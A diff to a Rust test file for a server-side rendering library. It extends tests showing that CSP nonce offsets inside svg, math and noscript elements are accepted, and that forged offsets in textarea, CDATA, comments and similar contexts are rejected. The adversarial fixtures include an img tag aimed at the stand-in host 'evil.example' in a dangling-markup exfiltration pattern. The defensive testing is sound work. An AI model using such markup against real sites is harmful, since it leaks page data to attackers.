@@ -7248,7 +7248,7 @@ fn ppr_validate_nonce_offsets_rejects_forged_html_contexts() {
     assert!(matches!(res, Err(SsrError::Codec(_))), "{label} (fallback): expected Codec error, got {res:?}");
   };
 
-  // Valid <script>, <style>, attributes containing '>', <template>, and multiple tags.
+  // Valid <script>, <style>, attributes containing '>', <template>, foreign <svg>/<math>, <noscript>, and multiple tags.
   assert_prelude_ok("<script>1</script>", vec![7], "plain script");
   assert_prelude_ok("<style>.a{}</style>", vec![6], "plain style");
   let attr_gt = r#"<SCRIPT type="module" data-x=">">1</SCRIPT>"#;
@@ -7257,6 +7257,16 @@ fn ppr_validate_nonce_offsets_rejects_forged_html_contexts() {
   assert_prelude_ok(tmpl, vec![tmpl.find(">1").unwrap()], "script inside template");
   let multi = r#"<style>a{}</style><script src="/a.js"></script>"#;
   assert_prelude_ok(multi, vec![6, multi.find("></script>").unwrap()], "style and script");
+  let svg_valid = r#"<svg><script>if (a < b) { const s = "<style>x</style>"; }</script><style>.a{}</style></svg>"#;
+  assert_prelude_ok(svg_valid, vec![svg_valid.find(">if").unwrap(), svg_valid.find(">.a").unwrap()], "script and style inside foreign svg");
+  let svg_sc_next = "<svg><script/><style>.a{}</style></svg>";
+  assert_prelude_ok(svg_sc_next, vec![svg_sc_next.find(">.a").unwrap()], "style after self-closing script inside svg");
+  let math_valid = r#"<math><script>if (a < b) { const s = "<style>x</style>"; }</script><style>.m{}</style></math>"#;
+  assert_prelude_ok(math_valid, vec![math_valid.find(">if").unwrap(), math_valid.find(">.m").unwrap()], "script and style inside foreign math");
+  let math_sc_next = "<math><style/><script>1</script></math>";
+  assert_prelude_ok(math_sc_next, vec![math_sc_next.find(">1").unwrap()], "script after self-closing style inside math");
+  let noscript_valid = "<noscript><style>.n{}</style><script>1</script></noscript>";
+  assert_prelude_ok(noscript_valid, vec![noscript_valid.find(">.n").unwrap(), noscript_valid.find(">1").unwrap()], "style and script inside noscript");
 
   // Forged / adversarial offsets that MUST be rejected in both prelude and error_fallback_html.
   let attr_val = r#"<script data-x=">">1</script>"#;
@@ -7266,10 +7276,20 @@ fn ppr_validate_nonce_offsets_rejects_forged_html_contexts() {
   let textarea = "<textarea><script>x</script></textarea>";
   let title_raw = "<title><script>x</script></title>";
   let xmp = "<xmp><script>x</script></xmp>";
-  let noscript = "<noscript><script>x</script></noscript>";
+  let noembed = "<noembed><script>x</script></noembed>";
+  let noframes = "<noframes><script>x</script></noframes>";
   let iframe = "<iframe><script>x</script></iframe>";
   let plaintext = "<plaintext><script>x</script>";
-  let svg_foreign = "<svg><script>x</script></svg>";
+  let svg_cdata = "<svg><![CDATA[<script>x</script>]]></svg>";
+  let svg_sc = "<svg><script/></svg>";
+  let math_sc = "<math><style/></math>";
+  let svg_nonce = r#"<svg><script nonce="fixed">x</script></svg>"#;
+  let math_nonce = r#"<math><style nonce="fixed">.m{}</style></math>"#;
+  let noscript_nonce = r#"<noscript><style nonce="fixed">.n{}</style></noscript>"#;
+  let svg_raw_script = r#"<svg><script>const s = "<style>x</style>";</script></svg>"#;
+  let math_raw_style = "<math><style>/* <script>x</script> */</style></math>";
+  let noscript_comment = "<noscript><!--<script>x</script>--></noscript>";
+  let noscript_textarea = "<noscript><textarea><script>x</script></textarea></noscript>";
   let img_exfil = r#"<img src="https://evil.example/?x=" alt=">">"#;
 
   let cases: &[(&str, usize, &str)] = &[
@@ -7295,10 +7315,20 @@ fn ppr_validate_nonce_offsets_rejects_forged_html_contexts() {
     (textarea, textarea.find(">x").unwrap(), "script inside textarea"),
     (title_raw, title_raw.find(">x").unwrap(), "script inside title"),
     (xmp, xmp.find(">x").unwrap(), "script inside xmp"),
-    (noscript, noscript.find(">x").unwrap(), "script inside noscript"),
+    (noembed, noembed.find(">x").unwrap(), "script inside noembed"),
+    (noframes, noframes.find(">x").unwrap(), "script inside noframes"),
     (iframe, iframe.find(">x").unwrap(), "script inside iframe"),
     (plaintext, plaintext.find(">x").unwrap(), "script inside plaintext"),
-    (svg_foreign, svg_foreign.find(">x").unwrap(), "script inside foreign svg"),
+    (svg_cdata, svg_cdata.find(">x").unwrap(), "script inside svg cdata"),
+    (svg_sc, svg_sc.find("/>").unwrap() + 1, "self-closing script inside svg"),
+    (math_sc, math_sc.find("/>").unwrap() + 1, "self-closing style inside math"),
+    (svg_nonce, svg_nonce.find(">x").unwrap(), "svg script with existing nonce"),
+    (math_nonce, math_nonce.find(">.m").unwrap(), "math style with existing nonce"),
+    (noscript_nonce, noscript_nonce.find(">.n").unwrap(), "noscript style with existing nonce"),
+    (svg_raw_script, svg_raw_script.find(">x").unwrap(), "style inside svg script body"),
+    (math_raw_style, math_raw_style.find(">x").unwrap(), "script inside math style body"),
+    (noscript_comment, noscript_comment.find(">x").unwrap(), "script inside noscript comment"),
+    (noscript_textarea, noscript_textarea.find(">x").unwrap(), "script inside noscript textarea"),
   ];
   for &(html, off, label) in cases {
     assert_prelude_err(html, vec![off], label);
@@ -7364,4 +7394,60 @@ fn ppr_validate_enforces_emitted_bytes_and_head_keys_invariants() {
     WireHeadKey::Preload((None, "/Data/File.JSON".into())),
   ];
   assert!(PostponedState::from_bytes(&postcard::to_allocvec(&w_ok).expect("encode")).is_ok());
+}
+
+#[cfg(not(target_arch = "wasm32"))]
+#[tokio::test]
+async fn ppr_svg_math_and_noscript_nonce_roundtrip_and_resume() {
+  use cordis_ssr::{ErrorMode, PostponedSlots, PostponedState, RenderOptions, SsrError, postpone_with_fallback, prerender, resume};
+
+  let fallback = Html::Fragment(vec![
+    h("svg").child(h("script").child(raw("window.__svgFb=1;"))),
+    h("math").child(h("style").child(raw(".math-fb{color:red}"))),
+    h("noscript").child(h("style").child(raw(".noscript-fb{display:block}"))),
+  ]);
+  let page = document(
+    "en",
+    h("head").child(title("Foreign Nonce PPR")).child(h("noscript").child(h("style").child(raw(".head-ns{margin:0}")))),
+    h("body")
+      .child(h("svg").child(h("script").child(raw(r#"if (1 < 2) { const s = "<style>fake</style>"; }"#))).child(h("style").child(raw(".svg-a{fill:none}"))))
+      .child(h("math").child(h("script").child(raw("const m = 1 < 2;"))).child(h("style").child(raw(".math-a{color:blue}"))))
+      .child(h("noscript").child(h("style").child(raw(".body-ns{color:green}"))).child(h("script").child(raw("window.__ns=1;"))))
+      .child(postpone_with_fallback("slot_fb", h("span").text("loading"), Some(fallback))),
+  );
+
+  let state = prerender(page).await.expect("prerender with svg/math/noscript tags");
+  let bytes = state.to_bytes().expect("serialize PostponedState");
+  let decoded = PostponedState::from_bytes(&bytes).expect("PostponedState::from_bytes must accept svg/math/noscript nonce offsets");
+  assert_eq!(decoded, state);
+
+  let nonce = "n0nc3_foreign_test_123";
+  let slots = PostponedSlots::new().try_insert("slot_fb", async { Err::<Html, SsrError>(SsrError::Deferred("boom".into())) });
+  let html = drain_html_stream(resume(&decoded, slots, RenderOptions::new().with_nonce(nonce).with_error_mode(ErrorMode::Fallback))).await.expect("resume with CSP nonce and error fallback");
+
+  let expected_snippets = [
+    format!(r#"<noscript><style nonce="{nonce}">.head-ns{{margin:0}}</style></noscript>"#),
+    format!(r#"<svg><script nonce="{nonce}">if (1 < 2) {{ const s = "<style>fake</style>"; }}</script><style nonce="{nonce}">.svg-a{{fill:none}}</style></svg>"#),
+    format!(r#"<math><script nonce="{nonce}">const m = 1 < 2;</script><style nonce="{nonce}">.math-a{{color:blue}}</style></math>"#),
+    format!(r#"<noscript><style nonce="{nonce}">.body-ns{{color:green}}</style><script nonce="{nonce}">window.__ns=1;</script></noscript>"#),
+    format!(r#"<svg><script nonce="{nonce}">window.__svgFb=1;</script></svg>"#),
+    format!(r#"<math><style nonce="{nonce}">.math-fb{{color:red}}</style></math>"#),
+    format!(r#"<noscript><style nonce="{nonce}">.noscript-fb{{display:block}}</style></noscript>"#),
+  ];
+  for snippet in &expected_snippets {
+    assert!(html.contains(snippet), "missing expected nonce-injected snippet `{snippet}` in:\n{html}");
+  }
+  assert!(!html.contains(r#"<style nonce="n0nc3_foreign_test_123">fake</style>"#), "string literal inside svg script must not receive a nonce:\n{html}");
+}
+
+#[test]
+fn find_head_close_preserves_foreign_and_noscript_skipping() {
+  let doc_ns = "<head><noscript></head></noscript></head>";
+  assert_eq!(find_head_close(doc_ns), Some(doc_ns.rfind("</head>").unwrap()));
+
+  let doc_svg = "<head><svg></head></svg></head>";
+  assert_eq!(find_head_close(doc_svg), Some(doc_svg.rfind("</head>").unwrap()));
+
+  let doc_math = "<head><math></head></math></head>";
+  assert_eq!(find_head_close(doc_math), Some(doc_math.rfind("</head>").unwrap()));
 }
